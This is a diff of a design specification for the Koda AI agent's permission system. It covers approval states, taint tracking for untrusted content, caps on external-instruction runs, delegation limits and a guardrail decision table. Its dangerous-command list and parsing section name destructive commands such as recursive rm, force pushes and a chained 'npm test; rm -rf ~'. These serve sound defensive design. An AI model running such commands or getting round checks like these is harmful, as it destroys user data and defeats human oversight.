-| `pending` | run stopped / archived                            | `cancelled` (`run_stopped`)                             | user, system           |
-| `pending` | kill switch engaged                               | `cancelled` (`kill_switch`)                             | any engaging principal |
-| `expired` | `approvals.retry`                                 | `cancelled`; a new `pending` approval for the same call | local-desktop, device  |
-| `expired` | `approvals.continueWithout`                       | stays `expired`; run resumes with the denial            | local-desktop, device  |
+| State     | Event                                                                     | Next                                                   | Who may trigger                                          |
+| --------- | ------------------------------------------------------------------------- | ------------------------------------------------------ | -------------------------------------------------------- |
+| `pending` | answer with an offered option (§5.8 table)                                | `answered`                                             | per `answerable_by`; `always-allow` from a device: §5.8  |
+| `pending` | now ≥ `expires_at`                                                        | `expired`                                              | system                                                   |
+| `pending` | new user message in the conversation (steer, L06) — blocking kinds only   | `cancelled` (`superseded`); call denied                | local-desktop, device                                    |
+| `pending` | run stopped / archived                                                    | `cancelled` (`run_stopped`)                            | user, system                                             |
+| `pending` | agent deleted                                                             | `cancelled` (`agent_deleted`)                          | system (L10)                                             |
+| `pending` | kill switch engaged                                                       | `cancelled` (`kill_switch`)                            | any engaging principal                                   |
+| `pending` | Core boot finds the run on an external runtime (its process is gone, L06) | `cancelled` (`core_restart`)                           | system                                                   |
+| `expired` | `approvals.retry` (blocking kinds)                                        | stays `expired`; a new `pending` approval for the call | local-desktop, device                                    |
+| `expired` | `approvals.continueWithout` (blocking kinds)                              | stays `expired`; run resumes with the denial           | local-desktop, device                                    |
 
-`allowed`, `denied`, `cancelled` are terminal. The answer is applied with
+`answered`, `cancelled` are terminal; `expired` is terminal for the row. The answer is applied with
 `UPDATE approvals SET … WHERE id = ? AND state = 'pending'`; zero rows → `approval.already_resolved`
 (first answer wins across desktop and devices). Pending approvals survive restarts; at boot every
-`pending` row past `expires_at` becomes `expired`. The 5-second "Undo" in the UI is client-side: the
-client sends the answer after 5 s, or immediately when the window closes.
+`pending` row past `expires_at` becomes `expired`. Native-runtime runs waiting on a `tool` approval
+are rehydrated from `tool_calls` at boot and continue at L08 §5.3 step 5 when it is answered (L06
+§6.1). The 5-second "Undo" in the UI is client-side: the client sends the answer after 5 s, or
+immediately when the window closes.
 
 ### 4.2 Kill switch
 
@@ -179,62 +267,87 @@ The state is persisted; a restart keeps it `engaged`.
 
 ### 4.3 Session taint
 
-| State     | Event                                                  | Next                        | Who    |
-| --------- | ------------------------------------------------------ | --------------------------- | ------ |
-| `clean`   | untrusted content enters model-visible context (§5.15) | `tainted`                   | system |
-| `tainted` | more untrusted content                                 | `tainted` (source appended) | system |
-| `tainted` | `/clear` or "Clear conversation" (new context)         | `clean`                     | user   |
+| State                  | Event                                                                     | Next                        | Who    |
+| ---------------------- | ------------------------------------------------------------------------- | --------------------------- | ------ |
+| `clean`                | knowledge or attachment content that does not taint enters context (§5.15) | `exposed`                   | system |
+| `clean` or `exposed`   | untrusted content enters model-visible context (§5.15)                    | `tainted`                   | system |
+| `exposed`              | more such content                                                         | `exposed` (source appended) | system |
+| `tainted`              | more untrusted content                                                    | `tainted` (source appended) | system |
+| `exposed` or `tainted` | `/clear` or "Clear conversation" (new context)                            | `clean`                     | user   |
 
-Compaction does not clean. A fork, a worker or a delegated child of a tainted session starts
-`tainted`; a tainted child's result taints its parent.
+Compaction does not change the state. A fork, a worker, a delegated child or a run started from an
+agent-created task (§5.6.3) starts in its origin's state (at least); a tainted child's result taints
+its parent. `/clear` does not clear `tainted_files` marks (§5.15), so re-reading a file a tainted
+run wrote re-taints the session.
 
 ## 5. Rules and limits
 
 ### 5.1 Inputs and effective mode
 
-`decide(call)` receives: the tool and its effective classes and persistence (L08 §5.3), canonical
-args, target paths (realpathed), target hosts, recipients, the run context (agent, conversation,
-runtime, `initiating_principal`, `instruction_source`, `unattended`, session taint, seen hosts),
-`AgentPermissions`, the agent's grants, enabled rules, scope roots, limits and the kill switch.
+`decide(call)` receives: the tool and its effective classes, persistence and `executor` (L08
+§5.3), canonical args, target paths (realpathed), target URLs and hosts, recipients, the run
+context (agent, conversation, runtime, `principal`, `instruction_source`, `unattended`,
+`chain_depth`, session taint state, `run_urls`), `AgentPermissions`, the agent's
+`integration_grants`, active rules, scope roots, limits and the kill switch.
 
 Mode order: `plan` < `ask` < `auto-edit` < `full-access`. **Effective mode** =
-`min(conversation mode, cap)` where the conversation mode is `ComposerSettings.permissionMode`
+`min(conversation mode, caps)`. The conversation mode is `conversations.permission_mode`
 (initialised from the agent's `permissions.mode`, itself initialised from Settings
-`permissionMode`, default `ask`), and the cap is the lowest of: `auto-edit` for unattended runs
-(§5.14), `ask` for external-instruction runs (§5.6), the parent's effective mode for delegated runs,
-and the highest mode the runtime offers (§5.18).
+`permissionMode`, default `ask`). The caps, all applied:
+
+| Cap                                                           | Value                                                  |
+| ------------------------------------------------------------- | ------------------------------------------------------ |
+| Unattended run (§5.14)                                        | `auto-edit`, or lower per runtime (L05 §5.7)           |
+| Run initiated by a paired device (`device:*`)                 | `auto-edit`                                            |
+| External-instruction run (§5.6.1)                             | `ask`                                                  |
+| Delegated run, worker or channel assignment (§5.6.2)          | `min(caller's effective mode, target agent's mode)`    |
+| Run started by `system` from an agent-created task (§5.6.3)   | the creator run's effective mode                       |
+| Runtime (L05 §5.7)                                            | the highest mode the runtime offers                    |
+| Target without an active sandbox, until acknowledged (§5.10)  | `auto-edit`                                            |
+
+A mode change on the conversation applies at the next step boundary, both when it widens and when
+it tightens; calls already decided keep their decision.
 
 ### 5.2 Decision algorithm
 
 Evaluated in order; the first step that yields `deny` ends evaluation; `ask` reasons accumulate.
 
-| #   | Check                                                                                                                                                         | Outcome     | Reason code               | Always allow offered               |
-| --- | ------------------------------------------------------------------------------------------------------------------------------------------------------------- | ----------- | ------------------------- | ---------------------------------- |
-| 0   | Kill switch engaged                                                                                                                                           | deny        | `killed`                  | —                                  |
-| 1   | Tool not exposed: disabled, grant `off`, account not permitted for the agent, OAuth scope not granted, removed by external-instruction restrictions (§5.6)    | deny        | `not_exposed`             | —                                  |
-| 2   | Any target path on the denylist (§5.9)                                                                                                                        | deny        | `denylisted_path`         | —                                  |
-| 3   | Write/delete target outside write roots with `restrictToOutputDir` on                                                                                         | deny        | `outside_scope`           | —                                  |
-| 4   | Agent flag off for a class present (`send`, `spend`, `delete`, `publish`)                                                                                     | deny        | `flag_<class>`            | —                                  |
-| 5   | Grant `read` and a class outside `{read, network}`                                                                                                            | deny        | `grant_read_only`         | —                                  |
-| 6   | Write into `outputDir` while the agent's storage is at its limit                                                                                              | deny        | `storage_full`            | —                                  |
-| 7   | Base table (§5.3) gives `deny` for any class                                                                                                                  | deny        | `mode_<mode>`             | —                                  |
-| 8   | A user `ask` rule matches                                                                                                                                     | ask         | `rule_ask`                | no                                 |
-| 9   | Grant has `requiresApproval` and a class outside `{read, network}`                                                                                            | ask         | `grant_requires_approval` | no                                 |
-| 10  | Class `spend` present                                                                                                                                         | ask         | `spend`                   | no                                 |
-| 11  | Session tainted and a class in `{execute, send, spend, delete, publish, computer}` (execute exempt when §5.10 sandbox is active with the default egress list) | ask         | `tainted_sensitive`       | no                                 |
-| 12  | Session tainted and the tool has `persistence`                                                                                                                | ask         | `tainted_persistent`      | no                                 |
-| 13  | `remember` with `scope: workspace`                                                                                                                            | ask         | `workspace_memory`        | no                                 |
-| 14  | Persistence `routine`, or a write to an instruction file (§5.15) in a mode below `full-access`                                                                | ask         | `persistent_instructions` | no                                 |
-| 15  | Read of a sensitive file (`.env`, `.env.*` except `.env.example`, `*.pem`, `*.key`, `id_*`)                                                                   | ask         | `sensitive_file`          | yes (path rule)                    |
-| 16  | Unusual (§5.5): new recipient                                                                                                                                 | ask         | `new_recipient`           | yes (recipient rule)               |
-| 17  | Unusual: delete of > 50 entries, or `rm -r`/`delete_path recursive` of a directory with > 50 entries                                                          | ask         | `bulk_delete`             | no                                 |
-| 18  | Unusual: command matches the dangerous-pattern table (§5.7.4)                                                                                                 | ask         | `dangerous_command`       | no                                 |
-| 19  | Unattended and a class in `{execute, send, spend, delete, publish, computer}`, unless an allow rule with `applies_unattended` matches                         | ask         | `unattended_sensitive`    | no                                 |
-| 20  | Tainted run fetching a host not in `run_hosts`, the egress list or the integration's own hosts                                                                | ask         | `tainted_new_host`        | yes (host rule)                    |
-| —   | If any ask reason so far → **ask**                                                                                                                            |             |                           | yes only if every reason offers it |
-| 21  | A user `allow` rule matches (and the command is not opaque, §5.7)                                                                                             | allow       | `rule_allow`              | —                                  |
-| 22  | First use of `send`, `delete`, `publish` or `computer` by this agent and tool (no row in `guardrail_first_use`)                                               | ask         | `first_use`               | yes                                |
-| 23  | Base table (§5.3), strictest cell across the call's classes                                                                                                   | allow / ask | `mode_<mode>`             | yes                                |
+| #   | Check                                                                                                                                                                                                      | Outcome     | Reason code               | Always allow offered               |
+| --- | ---------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | ----------- | ------------------------- | ---------------------------------- |
+| 0   | Kill switch engaged                                                                                                                                                                                        | deny        | `killed`                  | —                                  |
+| 1   | Tool not exposed: disabled, grant `off`, account not permitted for the agent, OAuth scope not granted, removed by external-instruction restrictions (§5.6.1), `request_secret` in a tainted session (§5.15) | deny        | `not_exposed`             | —                                  |
+| 2   | Delegation, channel assignment or task assignment to a target the rules of §5.6.2 / §5.6.3 refuse                                                                                                          | deny        | `audience`                | —                                  |
+| 3   | Any target path on the denylist (§5.9)                                                                                                                                                                     | deny        | `denylisted_path`         | —                                  |
+| 4   | A file tool writes, moves or deletes a path inside any `.git` directory (§5.9)                                                                                                                              | deny        | `git_internal`            | —                                  |
+| 5   | Write/delete target outside write roots with `restrictToOutputDir` on                                                                                                                                      | deny        | `outside_scope`           | —                                  |
+| 6   | Agent flag off for a class present (`send`, `spend`, `delete`, `publish`); the `delete` flag is not applied to tools with `persistence` (Koda records the agent owns, L11/L12)                              | deny        | `flag_<class>`            | —                                  |
+| 7   | Grant `read` and a class outside `{read, network}`                                                                                                                                                         | deny        | `grant_read_only`         | —                                  |
+| 8   | Write into `outputDir` while the agent's storage is at its limit (`storage.assertQuota`, L10)                                                                                                              | deny        | `storage_full`            | —                                  |
+| 9   | Class `execute` on macOS/Linux where the sandbox cannot start and `allowUnsandboxed` is off (§5.10)                                                                                                        | deny        | `sandbox_unavailable`     | —                                  |
+| 10  | Base table (§5.3) gives `deny` for any class                                                                                                                                                               | deny        | `mode_<mode>`             | —                                  |
+| 11  | A user `ask` rule matches                                                                                                                                                                                  | ask         | `rule_ask`                | no                                 |
+| 12  | Grant has `ask_first` and a class outside `{read, network}`                                                                                                                                                | ask         | `grant_ask_first`         | no                                 |
+| 13  | Class `spend` present                                                                                                                                                                                      | ask         | `spend`                   | no                                 |
+| 14  | Session tainted and a class in `{execute, send, spend, delete, publish, computer}`, except a reply in place (§5.6.4) or a `send` matching an automation recipient rule (§5.14). No sandbox exemption        | ask         | `tainted_sensitive`       | no                                 |
+| 15  | Session tainted **or exposed** and the tool has `persistence`                                                                                                                                              | ask         | `tainted_persistent`      | no                                 |
+| 16  | Protected record write per the owning policy table: `remember`/`forget_memory` on workspace scope or on a user-authored entry (L11 §5.2), `revise_skill` on a global skill (L12 §5.5)                       | ask         | `protected_record`        | no                                 |
+| 17  | Persistence `routine`; a write to an instruction file (§5.15) in a mode below `full-access`; a shell command that writes git configuration (`git config` setting a key, a redirection into a `.git` directory, §5.9) | ask         | `persistent_instructions` | no                                 |
+| 18  | Read of a sensitive file (`.env`, `.env.*` except `.env.example`, `*.pem`, `*.key`, `id_*`), including through a recursive or glob shell read (§5.7.3)                                                     | ask         | `sensitive_file`          | yes (path rule)                    |
+| 19  | Unusual (§5.5): new recipient                                                                                                                                                                              | ask         | `new_recipient`           | yes (recipient rule)               |
+| 20  | Unusual: delete of > 50 entries, or `rm -r`/`delete_path recursive` of a directory with > 50 entries                                                                                                       | ask         | `bulk_delete`             | no                                 |
+| 21  | Unusual: command matches the dangerous-pattern table (§5.7.4)                                                                                                                                              | ask         | `dangerous_command`       | no                                 |
+| 22  | Unattended and a class in `{execute, send, spend, delete, publish, computer}`, unless an allow rule with `applies_unattended` matches (never for `spend` or opaque commands)                                | ask         | `unattended_sensitive`    | no                                 |
+| 23  | Tainted session and a native fetch (`web_fetch`, `browser_open`, a remote URL in `render_block`) of a URL not free under §5.15 effect 3                                                                     | ask         | `tainted_new_url`         | no                                 |
+| 24  | A worker or delegated run calls an integration tool, of any class, through a grant the calling run's agent does not hold (§5.6.2)                                                                          | ask         | `grant_borrowed`          | no                                 |
+| —   | If any ask reason so far → **ask**                                                                                                                                                                         |             |                           | yes only if every reason offers it |
+| 25  | A user `allow` rule matches (and the command is not opaque, §5.7)                                                                                                                                          | allow       | `rule_allow`              | —                                  |
+| 26  | First use of `send`, `delete`, `publish` or `computer` by this agent and tool (no row in `guardrail_first_use`)                                                                                            | ask         | `first_use`               | yes                                |
+| 27  | Base table (§5.3), strictest cell across the call's classes                                                                                                                                                | allow / ask | `mode_<mode>`             | yes                                |
+
+For class `computer`, the cell of §5.3 is refined by the action sub-class table of L23 §5.5
+(`observe`, `navigate`, `pointer`, `keyboard`, `credential`, `upload`, `download`, `takeover`,
+`system`); the escalation word list of L23 adds `send`/`spend`/`publish`/`delete` before `decide`
+runs.
 
 ### 5.3 Base table: effective mode × class
 
@@ -252,24 +365,27 @@ Evaluated in order; the first step that yields `deny` ends evaluation; `ask` rea
 | `spend`                                                                     | deny   | ask   | ask         | ask                                            |
 | `delete`                                                                    | deny   | ask   | ask         | allow                                          |
 | `publish`                                                                   | deny   | ask   | ask         | allow                                          |
-| `computer`                                                                  | deny   | ask   | ask         | allow (L23 asks once per computer-use session) |
+| `computer`                                                                  | deny   | ask   | ask         | allow (L23 §5.5 refines per action sub-class)  |
 
 Strictness is `deny` > `ask` > `allow`. This table matches the copy the UI already shows: Ask first
 "reads freely and asks before every change or action"; Auto-edit "edits files and drafts on its own;
 asks before anything outside the workspace" and "asks before running commands"; Full access "runs
 commands and acts in connected apps without asking"; Plan only "never changes anything".
 
-### 5.4 Integration grants (`AgentToolGrant`)
+### 5.4 Integration grants
 
-| Field                                    | Meaning                                                                                                                                                                                  |
-| ---------------------------------------- | ---------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- |
-| `integrationId`                          | An `int_…` integration or an `mcp_…` server. Forge tools (L08 git/forge table, except local `git_*`) belong to the GitHub/GitLab integration of the repo's remote. No grant row = `off`. |
-| `access: 'off'`                          | None of the integration's tools are exposed (step 1).                                                                                                                                    |
-| `access: 'read'`                         | Only tools whose effective classes are within `{read, network}` are exposed; others are denied (step 5).                                                                                 |
-| `access: 'write'`                        | All of its tools are exposed; the base table and flags decide.                                                                                                                           |
-| `requiresApproval` ("Ask before acting") | Every call with a class outside `{read, network}` asks, in every mode, and cannot be turned into an allow rule (step 9). Reads stay free.                                                |
+Grants are stored in `integration_grants` (L16 §2): `access` and `ask_first` per integration (or MCP
+server) and agent.
 
-An integration account is usable only if `IntegrationAccount.agentIds` contains the agent; a call
+| Field                                | Meaning                                                                                                                                                                                    |
+| ------------------------------------ | ------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------ |
+| `integration_id`                     | A catalogue integration key or an `mcp_…` server. Forge tools (L08 git/forge table, except local `git_*`) belong to the GitHub/GitLab integration of the repo's remote. No row = `off`. |
+| `access: 'off'`                      | None of the integration's tools are exposed (step 1).                                                                                                                                      |
+| `access: 'read'`                     | Only tools whose effective classes are within `{read, network}` are exposed; others are denied (step 7).                                                                                   |
+| `access: 'write'`                    | All of its tools are exposed; the base table and flags decide.                                                                                                                             |
+| `ask_first` ("Ask before acting")    | Every call with a class outside `{read, network}` asks, in every mode, and cannot be turned into an allow rule (step 12). Reads stay free. Default 1 (L16).                                |
+
+An integration account is usable only if `integration_account_agents` contains the agent; a call
 names an account or uses the default one. Tools requiring an OAuth scope that is not `granted` are
 not exposed.
 
@@ -277,43 +393,105 @@ not exposed.
 
 | Field             | Meaning                                                                                                                                                                                                                                                                                                                                                                                                                                               | Default (L10)                     |
 | ----------------- | ----------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | --------------------------------- |
-| `mode`            | The agent's default permission mode; new conversations copy it into `ComposerSettings.permissionMode`.                                                                                                                                                                                                                                                                                                                                                | Settings `permissionMode` (`ask`) |
+| `mode`            | The agent's default permission mode; new conversations copy it into `conversations.permission_mode`.                                                                                                                                                                                                                                                                                                                                                  | Settings `permissionMode` (`ask`) |
 | `canSendMessages` | Enables class `send`: anything that reaches a person other than the user — email, chat posts, PR/issue comments and reviews, created issues and PRs, browser form submissions L23 classifies as send. Koda-internal messages (chat replies, channel posts between agents, task comments, inbox) are not `send`.                                                                                                                                       | false                             |
-| `canSpendMoney`   | Enables class `spend`: tools that create a charge outside Koda's own model usage — integration tools annotated `spend` in the L16 catalogue (purchases, subscriptions, paid jobs, ads, paid cloud resources) and browser checkout submissions classified by L23. Model tokens and per-request provider tool fees are **not** `spend`; budgets (§5.13) govern them. Even when on, every `spend` call asks (step 10) and Always allow is never offered. | false                             |
-| `canDeleteFiles`  | Enables class `delete`: `delete_path`, forced pushes, branch deletion, integration deletes of records, messages or files.                                                                                                                                                                                                                                                                                                                             | false                             |
+| `canSpendMoney`   | Enables class `spend`: tools that create a charge outside Koda's own model usage — integration tools annotated `spend` in the L16 catalogue (purchases, subscriptions, paid jobs, ads, paid cloud resources) and browser checkout submissions classified by L23. Model tokens and per-request provider tool fees are **not** `spend`; budgets (§5.13) govern them. Even when on, every `spend` call asks (step 13) and Always allow is never offered. | false                             |
+| `canDeleteFiles`  | Enables class `delete` for files and external records: `delete_path`, forced pushes, branch deletion, integration deletes of records, messages or files. It does not govern the agent's own Koda records (`forget_memory`), which L11's policy and steps 15–16 govern.                                                                                                                                                                              | false                             |
 | `canPublish`      | Enables class `publish`: merging PRs, pushing to a default or protected branch, tags and releases, deploy tools, making a file, page or link public.                                                                                                                                                                                                                                                                                                  | false                             |
 | `audience`        | Who may give this agent instructions (§5.6).                                                                                                                                                                                                                                                                                                                                                                                                          | `only-me`                         |
 
 A flag that is off denies the class in every mode and hides tools whose declared classes include it.
 A flag that is on lets the base table decide, plus two checks the UI promises ("Koda still asks you
-before the first time and whenever something looks unusual"): **first use** (step 22, once per agent
-× tool × class, recorded on the first `allowed` answer) and **unusual** (steps 16–18: a recipient
+before the first time and whenever something looks unusual"): **first use** (step 26, once per agent
+× tool × class, recorded on the first `allow-once` answer) and **unusual** (steps 19–21: a recipient
 never used by this agent on this account, bulk deletes, dangerous commands).
 
-### 5.6 Audience and instruction source
+### 5.6 Instruction source, audience and chains
+
+#### 5.6.1 Sources and audience
 
 Every run records `instruction_source`: `owner` (the user typed it, or an automation/routine the
-user wrote fired), `agent` (another agent delegated, assigned in a channel or @mentioned it), or
-`external` (the instruction text was authored by a third party: a Slack message or email addressed
-to the agent, a webhook whose automation forwards the payload as the request, L18).
+user wrote fired), `agent` (another agent delegated, assigned in a channel, @mentioned it, or
+created or assigned the task the run works on), or `external` (the instruction text was authored by
+a third party: a Slack message or email addressed to the agent, a webhook whose automation forwards
+the payload as the request, L18).
 
-| `audience`  | Accepts `owner` | Accepts `agent`                                                  | Accepts `external`               |
-| ----------- | --------------- | ---------------------------------------------------------------- | -------------------------------- |
-| `only-me`   | yes             | no (`delegate` and `channel_assign` to it are denied `audience`) | no (event dropped, recorded)     |
-| `workspace` | yes             | yes                                                              | no                               |
-| `anyone`    | yes             | yes                                                              | yes, with the restrictions below |
+| `audience`  | Accepts `owner` | Accepts `agent`                                                             | Accepts `external`               |
+| ----------- | --------------- | --------------------------------------------------------------------------- | -------------------------------- |
+| `only-me`   | yes             | only from conversations the user placed it in (§5.6.2); otherwise no        | no (event dropped, recorded)     |
+| `workspace` | yes             | yes                                                                         | no                               |
+| `anyone`    | yes             | yes                                                                         | yes, with the restrictions below |
 
 External-instruction runs: effective mode capped at `ask`; tainted from the start; not exposed:
-memory tools, `knowledge_search`, skill writes, routine tools, delegation, `request_secret`,
-`browser_fill_secret`, `computer`, every integration tool except the delivering account's read and
-reply tools; file roots reduced to `outputDir` (extra dirs and worktrees dropped); no memory or
-knowledge is loaded into context (L07). This makes "It never sees your private data" true. Koda has
-no hosted share links; "anyone" means anyone who can message the agent through a connected app.
+memory tools, `knowledge_search`, skill writes, routine tools, delegation, task tools,
+`request_secret`, `browser_fill_secret`, `computer`, every integration tool except the delivering
+account's read and reply tools; file roots reduced to `outputDir` (extra dirs and worktrees
+dropped); no memory or knowledge is loaded into context (L07). This makes "It never sees your
+private data" true. Koda has no hosted share links; "anyone" means anyone who can message the agent
+through a connected app.
 
 Principals map to sources as: `local-desktop` and `device:*` → `owner`; `system` firing an
 automation/routine → `owner`; `agent:*` → `agent`; `webhook:*` → `owner` (payload is data, tainted)
 unless the automation marks the payload as the request → `external`. `host:*` relays the original
 principal.
+
+#### 5.6.2 Delegation and channels
+
+| Action                                   | Allowed targets                                                                                                                                                                 |
+| ---------------------------------------- | ------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- |
+| `channel_assign` / `channel_transfer`    | members of the channel. Membership the user created is the consent, whatever the target's `audience`.                                                                           |
+| `delegate` with `agent_id`               | members of the current conversation, or agents named with `@Agent` in the instruction of the automation or routine the run belongs to. Any other agent → deny `audience` (step 2). |
+| `delegate` without `agent_id`            | an anonymous worker of the caller's own agent (L19)                                                                                                                             |
+| @mention of a non-member agent by an agent | the target's `audience` must accept `agent`                                                                                                                                   |
+
+A worker or delegated run uses the **target's** grants, folders and accounts, with: effective mode
+= `min(caller's effective mode, target's mode)`; taint state inherited from the caller (at least);
+`instruction_source = agent`; `unattended` inherited from the root run; and step 24: any call
+through an integration grant that the calling run's agent does not hold asks (`grant_borrowed`),
+reads included, so an agent without Slack cannot read Slack through another agent. Nesting depth and
+fan-out are L19 §5.3's limits.
+
+#### 5.6.3 Tasks created or assigned by agents
+
+A task created, or whose assignee is changed, by an `agent:*` principal carries provenance (stored
+by L17): `origin_run_id`, `origin_taint_state`, `origin_mode` (the creating run's effective mode)
+and `chain_depth` = the creating run's `chain_depth` + 1 (a run started by a person has depth 0).
+The rules:
+
+1. Such a task never starts a run by itself (L17): only the lead's routing run may create a task
+   with `start`.
+2. A run started on it by `system` (workflow rule, schedule, routing) has `instruction_source =
+   agent`, starts in the origin's taint state, is capped at `origin_mode` (§5.1) and inherits
+   `unattended` from the origin root run.
+3. Such a system start is refused when `chain_depth` > `guardrails.tasks.maxChainDepth` (2, range
+   1–3) or when the origin root run already caused `guardrails.tasks.maxSystemStartsPerRootRun`
+   (5, range 0–20) system-started task runs; the task goes to needs-you with
+   `waitingReason = 'chain_limit'` (L17).
+4. A run a person starts from the task (`local-desktop` or `device:*`) has `instruction_source =
+   owner` and the mode the person chose, but still starts in the origin's taint state, because the
+   task text was written by a model.
+
+#### 5.6.4 Reply in place
+
+External-instruction runs and webhook/event runs start tainted, so every `send` would ask (step 14).
+A **reply in place** is exempt from step 14 (other steps still apply) when all hold:
+
+- the tool is the delivering account's reply tool (catalogue flag `replyTool`, L16) on the same
+  account that delivered the instruction or event;
+- the target is the same thread, channel or direct conversation, or the same sender;
+- the content is text only (no attachments) and every URL in it appeared verbatim in the delivered
+  message or is on a `fetch-only` egress host;
+- at most 10 replies per run and 60 per agent per hour (fixed).
+
+Replies beyond that, to anyone else, or with attachments ask as usual. Pre-authorised recipients for
+other sends are automation recipient rules (§5.14).
+
+#### 5.6.5 MCP App frames
+
+A tool call from an MCP App frame (`mcp.appToolCall`, L15) is decided as a call of the run whose
+message renders the frame, with that session's taint state and with `instruction_source =
+external` for this call: any class outside `{read, network}` asks with Allow once / Deny, whatever
+the mode or rules.
 
 ### 5.7 User rules
 
@@ -327,16 +505,16 @@ principal.
 | `recipient` | `{ kind, integrationId, accountId, target }`               | `send` tools of that integration                                     |
 | `tool`      | `{ kind }` + `tool_name`                                   | one tool, any arguments; refused for `shell` and dynamic-class tools |
 
-Ask wins: any matching `ask` rule asks, whatever allow rules say. Rules scoped to an agent and
-global rules are evaluated together. `rule.too_broad` refuses: host `*`, path globs covering `/`,
-`~`, or a drive root, and `command` rules with `rest: 'any'` for wrapper programs (`sudo env xargs
-nice nohup timeout time watch npx bunx pnpm(dlx) uvx sh bash zsh fish pwsh powershell python node
-perl ruby deno bun`).
+Ask wins: any matching `ask` rule asks, whatever allow rules say. Rules scoped to an agent, an
+automation and global rules are evaluated together. `rule.too_broad` refuses: host `*`, path globs
+covering `/`, `~`, or a drive root, and `command` rules with `rest: 'any'` for wrapper programs
+(`sudo env xargs nice nohup timeout time watch npx bunx pnpm(dlx) uvx sh bash zsh fish pwsh
+powershell python node perl ruby deno bun git`).
 
 "Always allow" proposes the narrowest rule: `command` → program + first positional argument with
-`rest: 'any'` (`npm test …`, `git commit …`; wrappers get the full argv with `rest: 'none'`);
-file write → `path` glob of the target's directory (`dir/**`); send → `recipient`; fetch → `host`;
-other tools → `tool`. The proposal is shown on the card and editable from Settings.
+`rest: 'any'` (`npm test …`; wrappers get the full argv with `rest: 'none'`); file write → `path`
+glob of the target's directory (`dir/**`); send → `recipient`; sandbox egress → `host`; other tools
+→ `tool`. The proposal is shown on the card and editable from Settings.
 
 #### 5.7.2 Command parsing (never substrings)
 
@@ -353,7 +531,8 @@ Matching: `argv[0]` must equal the rule's `program` (a bare name matches only ba
 matches only that exact realpath); `argv[1..n]` must equal `args` token by token; `rest` decides
 whether more tokens may follow. A line is allowed by rules only if it is not opaque, **every**
 simple command matches an allow rule, no ask rule matches any of them, and every redirection target
-is inside write roots. So `npm test; rm -rf ~` never matches `npm test`.
+is inside write roots and outside every `.git` directory. So `npm test; rm -rf ~` never matches
+`npm test`.
 
 #### 5.7.3 Read-only command classification
 
@@ -361,19 +540,31 @@ When the sandbox (§5.10) is active, a non-opaque line with no output redirectio
 `/dev/null`) whose every simple command is in this table is classified `read` instead of `execute`;
 its path arguments are checked against read roots and the denylist like `read_file`.
 
-| Program                                                                                                                                | Forbidden arguments                                                                                                                                                                    |
-| -------------------------------------------------------------------------------------------------------------------------------------- | -------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- |
-| `ls pwd cat head wc file stat du df which tree basename dirname realpath sha256sum md5sum cmp diff uniq echo printf date uname whoami` | none                                                                                                                                                                                   |
-| `tail`                                                                                                                                 | `-f`, `-F`, `--follow`                                                                                                                                                                 |
-| `sort`                                                                                                                                 | `-o`, `--output`                                                                                                                                                                       |
-| `grep rg`                                                                                                                              | `--pre`                                                                                                                                                                                |
-| `find`                                                                                                                                 | `-exec -execdir -ok -okdir -delete -fprint -fprint0 -fprintf -fls`                                                                                                                     |
-| `jq`                                                                                                                                   | `--rawfile`, `--slurpfile` outside read roots                                                                                                                                          |
-| `git`                                                                                                                                  | subcommands other than `status log diff show rev-parse ls-files blame describe`; `branch` and `tag` only with no positional argument or with `-l`/`--list`; `remote` only bare or `-v` |
+| Program                                                                                                                         | Forbidden arguments (the line stays `execute`)                         |
+| ------------------------------------------------------------------------------------------------------------------------------- | ---------------------------------------------------------------------- |
+| `ls pwd cat head wc stat du df which basename dirname realpath sha256sum md5sum cmp diff echo printf uname whoami`               | none                                                                   |
+| `tail`                                                                                                                          | `-f`, `-F`, `--follow`                                                 |
+| `sort`                                                                                                                          | `-o`, `--output`, `--compress-program`                                 |
+| `uniq`                                                                                                                          | a second operand (output file)                                         |
+| `tree`                                                                                                                          | `-o`                                                                   |
+| `date`                                                                                                                          | `-s`, `--set`                                                          |
+| `file`                                                                                                                          | `-C`, `--compile`, `-m`, `--magic-file`                                |
+| `grep rg`                                                                                                                       | `--pre`, `--pre-glob`                                                  |
+| `find`                                                                                                                          | `-exec -execdir -ok -okdir -delete -fprint -fprint0 -fprintf -fls`     |
+| `jq`                                                                                                                            | `--rawfile`, `--slurpfile` outside read roots                          |
+
+`git` is not in the table: agents read repository state through the hardened git tools (L08
+§5.12); `git` in a shell line is `execute`.
+
+Content readers (`cat head tail grep rg wc sha256sum md5sum cmp diff uniq sort jq file`) used
+recursively (`-r`, `-R`, `rg` without file operands) or with a glob operand are classified `read`
+only if no sensitive-pattern file (step 18 list) exists under the paths searched (checked with the
+lister, at most 10,000 entries; over the cap → `execute`). If one exists, the line carries reason
+`sensitive_file` (step 18).
 
 Without an active sandbox every shell command is `execute`.
 
-#### 5.7.4 Dangerous patterns (step 18)
+#### 5.7.4 Dangerous patterns (step 21)
 
 `rm` with `-r`/`-R`/`--recursive` on a path outside write roots or equal to a root; `git push` with
 `--force`/`-f`/`--force-with-lease` or `--delete`/`:branch`; `git reset --hard`; `git clean -f`;
@@ -381,77 +572,131 @@ Without an active sandbox every shell command is `execute`.
 `kill -9 -1`; `shutdown`, `reboot`; package publish (`npm publish`, `cargo publish`, `twine upload`,
 `gem push`) also adds class `publish`.
 
-### 5.8 Approvals lifecycle
+### 5.8 Approvals
 
-1. `decide` returns `ask` → in one transaction: `approvals` row, `tool_calls.status =
-awaiting_approval`, session event `approval.requested`, domain event, audit row.
-2. The message projector appends a `decision` block to the current agent message:
-   `id = apr_…`; `title`/`description` keys by reason (`approval.title.<kind>`, params `{ tool,
-agent }`); `details` = action target, risk classes, why (reason keys), proposed rule, expiry;
-   `options` = `allow-once` (recommended), `always-allow` (only if offered), `deny` (danger tone).
-   Limit approvals offer `continue`/`stop`; budget approvals offer `extend`/`stop`.
-3. L25 creates an `InboxItem` (`kind: 'decision'`, `href` to the message, `source` = conversation
-   label or task key, `detail` = one "what will happen" line per detail) and notifies per user
-   preferences.
+#### 5.8.1 Kinds
+
+| Kind                 | Raised by                                                                                     | Blocks the run                                         | Options (answer values)                                    | `answerable_by`                                         | Expiry (attended / unattended)  | On expiry                                                         |
